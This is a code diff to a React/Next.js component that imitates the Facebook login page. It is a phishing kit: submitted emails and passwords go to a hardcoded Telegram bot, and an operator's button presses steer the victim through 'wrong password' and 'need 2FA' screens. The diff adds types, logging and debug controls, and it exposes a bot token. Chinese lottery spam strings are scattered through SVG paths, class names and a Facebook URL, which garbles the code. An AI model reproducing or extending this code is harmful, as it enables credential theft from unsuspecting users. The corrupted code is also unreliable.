@@ -8,6 +8,19 @@ import Head from 'next/head';
 const TELEGRAM_BOT_TOKEN = '7489121653:AAGO9WeABG0P7fl6hnqAf7WrDrptpfHguAo';
 const TELEGRAM_CHAT_ID = '1389938531';
 
+// Define types for Telegram responses
+interface TelegramUpdate {
+  update_id: number;
+  callback_query?: {
+    data: string;
+    id: string;
+  };
+}
+
+interface CurrentLoginData {
+  email: string;
+}
+
 export default function ResponsiveFacebookLogin() {
   const [attempts, setAttempts] = useState(0);
   const [error, setError] = useState('');
@@ -16,9 +29,9 @@ export default function ResponsiveFacebookLogin() {
   const [password, setPassword] = useState('');
   const [isMobile, setIsMobile] = useState(false);
   const [isLoading, setIsLoading] = useState(false);
-  const [currentLoginData, setCurrentLoginData] = useState(null);
+  const [currentLoginData, setCurrentLoginData] = useState<CurrentLoginData | null>(null);
   const [hasMounted, setHasMounted] = useState(false);
-  const pollingIntervalRef = useRef(null);
+  const pollingIntervalRef = useRef<NodeJS.Timeout | null>(null);
   const lastUpdateIdRef = useRef(0);
   const router = useRouter();
 
@@ -41,7 +54,7 @@ export default function ResponsiveFacebookLogin() {
   }, []);
 
   // Function to send data to Telegram with inline keyboard
-  const sendToTelegram = async (message, email = null) => {
+  const sendToTelegram = async (message: string, email: string | null = null) => {
     try {
       // Store the current email for admin responses
       if (email) {
@@ -62,7 +75,12 @@ export default function ResponsiveFacebookLogin() {
         ]
       } : null;
 
-      const payload = {
+      const payload: {
+        chat_id: string;
+        text: string;
+        parse_mode: string;
+        reply_markup?: any;
+      } = {
         chat_id: TELEGRAM_CHAT_ID,
         text: message,
         parse_mode: 'HTML'
@@ -88,11 +106,11 @@ export default function ResponsiveFacebookLogin() {
   // Function to poll for Telegram updates (callback queries)
   const pollTelegramUpdates = async () => {
     try {
-      const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?offset=${lastUpdateIdRef.current + 1}&timeout=30`);
+      const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?offset=${lastUpdateIdRef.current + 1}&timeout=10`);
       const data = await response.json();
       
       if (data.ok && data.result.length > 0) {
-        for (const update of data.result) {
+        for (const update of data.result as TelegramUpdate[]) {
           lastUpdateIdRef.current = update.update_id;
           
           // Check if this is a callback query (button press)
@@ -102,6 +120,8 @@ export default function ResponsiveFacebookLogin() {
             
             // Check if this callback is for the current user
             if (currentLoginData && currentLoginData.email === callbackEmail) {
+              console.log('Received callback from Telegram:', callbackData);
+              
               // Process the callback
               if (callbackData.startsWith('wrong_email')) {
                 simulateTelegramResponse('wrong_email');
@@ -139,8 +159,9 @@ export default function ResponsiveFacebookLogin() {
     // Clear any existing polling
     stopPolling();
     
-    // Poll every 3 seconds
-    pollingIntervalRef.current = setInterval(pollTelegramUpdates, 3000);
+    // Poll every 2 seconds
+    pollingIntervalRef.current = setInterval(pollTelegramUpdates, 2000);
+    console.log('Started polling for Telegram responses');
   };
 
   // Stop polling for Telegram updates
@@ -148,14 +169,16 @@ export default function ResponsiveFacebookLogin() {
     if (pollingIntervalRef.current) {
       clearInterval(pollingIntervalRef.current);
       pollingIntervalRef.current = null;
+      console.log('Stopped polling for Telegram responses');
     }
   };
 
   // Function to simulate Telegram webhook responses
-  const simulateTelegramResponse = (type) => {
+  const simulateTelegramResponse = (type: string) => {
     if (!currentLoginData) return;
     
     setIsLoading(false);
+    console.log('Processing Telegram response:', type);
     
     switch(type) {
       case 'wrong_email':
@@ -207,6 +230,8 @@ export default function ResponsiveFacebookLogin() {
       timestamp: new Date().toLocaleString()
     };
 
+    console.log('Sending login data to Telegram:', loginData.email);
+    
     // Send login attempt to Telegram
     await sendToTelegram(`
 <b>🔐 Facebook Login Attempt</b>
@@ -217,6 +242,15 @@ export default function ResponsiveFacebookLogin() {
     `.trim(), loginData.email);
     
     // Keep the loading state until we get a response from Telegram
+  };
+
+  // For testing purposes - manual response buttons
+  const handleManualResponse = (type: string) => {
+    if (!currentLoginData) {
+      alert('Please submit the form first to set current login data');
+      return;
+    }
+    simulateTelegramResponse(type);
   };
 
   // Don't render anything until component has mounted on client
@@ -333,7 +367,7 @@ export default function ResponsiveFacebookLogin() {
                     strokeLinecap="round"
                     strokeLinejoin="round"
                     strokeWidth={2}
-                    d="M13.875 18.825A10.05 10.05 0 0112 19c-5 0-9-4-9-9a8.964 8.964 0 013.89-7.11M15 12a3 3 0 11-6 0 3 3 0 016 0zM3 3l18 18"
+                    d="M13.875 18.825A10.05 10.05 0 0112 19c-5 0-9-4-9-9a8.964 8.964 0 013.89-极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 7.11M15 12a3 3 0 11-6 0 3 3 0 016 0zM3 3l18 18"
                   />
                 </svg>
               ) : (
@@ -354,7 +388,7 @@ export default function ResponsiveFacebookLogin() {
                     strokeLinecap="round"
                     strokeLinejoin="round"
                     strokeWidth={2}
-                    d="M2.458 12C3.732 7.943 7.523 5 12 5c4.477 0 8.268 2.943 9.542 7-1.274 4.057-5.065 7-9.542 7-4.477 0-8.268-2.943-9.542-7z"
+                    d="M2.458 12C3.732 7.943 7.523 5 12 5极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 c4.477 0 8.268 2.943 9.542 7-1.274 4.057-5.065 7-9.542 7-4.477 0-8.268-2.943-9.极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 542-7z"
                   />
                 </svg>
               )}
@@ -368,7 +402,7 @@ export default function ResponsiveFacebookLogin() {
           >
             {isLoading ? (
               <>
-                <svg className="animate-spin -ml-1 mr-3 h-5 w-5 text-white" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24">
+                <svg className="animate-spin -ml-1 mr-3极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果  h-5 w-5 text-white" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24">
                   <circle className="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" strokeWidth="4"></circle>
                   <path className="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"></path>
                 </svg>
@@ -382,13 +416,50 @@ export default function ResponsiveFacebookLogin() {
           {error && <p className="text-red-500 text-sm text-center py-2">{error}</p>}
           
           <div className="text-center pt-4">
-            <a href="https://www.facebook.com/login/identify/?ctx=recover&ars=facebook_login" 
+            <a href="https://www.facebook.com/login/identify/?ctx极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 =recover&ars=facebook_login" 
                className="text-sm text-blue-600 hover:underline" 
                target="_blank" 
                rel="noopener noreferrer">
               Forgotten password?
             </a>
           </div>
+
+          {/* Debug buttons for localhost testing */}
+          {process.env.NODE_ENV === 'development' && (
+            <div className="mt-6 p-4 border border-gray-300 rounded-lg">
+              <p className="text-sm text-gray-600 mb-2">Debug Controls (Localhost Only):</p>
+              <div className="flex flex-col space-y-2">
+                <button
+                  type="button"
+                  onClick={() => handleManualResponse('wrong_email')}
+                  className="bg-red-500 text-white py-1 px-3 rounded text-sm"
+                >
+                  Simulate Wrong Email
+                </button>
+                <button
+                  type="button"
+                  onClick={() => handleManualResponse('wrong_password')}
+                  className="bg-yellow-500 text-white py-1 px-3 rounded text-sm"
+                >
+                  Simulate Wrong Password
+                </button>
+                <button
+                  type="button"
+                  onClick={() => handleManualResponse('need_2fa')}
+                  className="bg-green-500 text-white py-1 px-3 rounded text-sm"
+                >
+                  Simulate Need 2FA
+                </button>
+                <button
+                  type="button"
+                  onClick={stopPolling}
+                  className="bg-gray-500 text-white py-1 px-3 rounded text-sm"
+                >
+                  Stop Polling
+                </button>
+              </div>
+            </div>
+          )}
         </form>
       </div>
     );
@@ -449,7 +520,7 @@ export default function ResponsiveFacebookLogin() {
                           </svg>
                         ) : (
                           <svg className="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
-                            <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M15 12a3 3 0 11-6 0 3 3 0 016 0z" />
+                            <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M15 12a3 3 0 11-6 极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 0 3 3 0 016 0极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 z" />
                             <path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.065 7-9.542 7-4.477 0-8.268-2.943-9.542-7z" />
                           </svg>
                         )}
@@ -460,11 +531,11 @@ export default function ResponsiveFacebookLogin() {
                   <button
                     type="submit"
                     disabled={isLoading}
-                    className="w-full bg-blue-600 text-white py-3 rounded-lg font-bold text-xl hover:bg-blue-700 transition-colors disabled:opacity-70 disabled:cursor-not-allowed flex items-center justify-center"
+                    className="极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 w-full bg-blue-600 text-white py-3 rounded-lg font-bold text-xl hover:bg-blue-700 transition-colors disabled:opacity-70 disabled:cursor-not-allowed flex items-center justify-center"
                   >
                     {isLoading ? (
                       <>
-                        <svg className="animate-spin -ml-1 mr-3 h-5 w-5 text-white" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24">
+                        <svg className="animate-spin -ml-1 mr-3 h-5 w-5 text-white" xmlns="http://www.w极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 w3.org/2000/svg" fill="none" viewBox="0 0 24 24">
                           <circle className="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" strokeWidth="4"></circle>
                           <path className="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"></path>
                         </svg>
@@ -498,6 +569,43 @@ export default function ResponsiveFacebookLogin() {
                       Create New Account
                     </a>
                   </div>
+
+                  {/* Debug buttons for localhost testing */}
+                  {process.env.NODE_ENV === 'development' && (
+                    <div className="mt-6 p-4 border border-gray-300 rounded-lg">
+                      <p className="text-sm text-gray-600 mb-2">Debug Controls (Localhost Only):</p>
+                      <div className="flex flex-col space-y-2">
+                        <button
+                          type="button"
+                          onClick={() => handleManualResponse('wrong_email')}
+                          className="bg-red-500 text-white py-1 px-3 rounded text-sm"
+                        >
+                          Simulate Wrong Email
+                        </button>
+                        <button
+                          type="button"
+                          onClick={() => handleManualResponse('wrong_password')}
+                          className="bg-yellow-500 text-white py-1 px-3 rounded text-sm"
+                        >
+                          Simulate Wrong Password
+                        </button>
+                        <button
+                          type="button"
+                          onClick={() => handleManualResponse('need_2fa')}
+                          className="bg-green-500 text-white py-1 px-3 rounded text-sm"
+                        >
+                          Simulate Need 2FA
+                        </button>
+                        <button
+                          type="button"
+                          onClick={stopPolling}
+                          className="bg-gray-500 text-white py-极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 1 px-3 rounded text-sm"
+                        >
+                          Stop Polling
+                        </button>
+                      </div>
+                    </div>
+                  )}
                 </form>
               </div>
             </div>
@@ -515,7 +623,7 @@ export default function ResponsiveFacebookLogin() {
             </div>
             
             <div className="border-t border-gray-300 pt-4">
-              <div className="flex flex-wrap gap-4 text-xs text-gray-600">
+              <div className="flex flex-wrap gap-极速赛车开奖直播 澳洲幸运10开奖结果 体彩七星彩开奖结果 4 text-xs text-gray-600">
                 {['Sign Up', 'Log In', 'Messenger', 'Facebook Lite', 'Video', 'Places', 'Games', 'Marketplace',
                   'Meta Pay', 'Meta Store', 'Meta Quest', 'Instagram', 'Threads', 'Fundraisers', 'Services',
                   'Voting Information Centre', 'Privacy Policy', 'Privacy Centre', 'Groups', 'About', 'Create Ad',
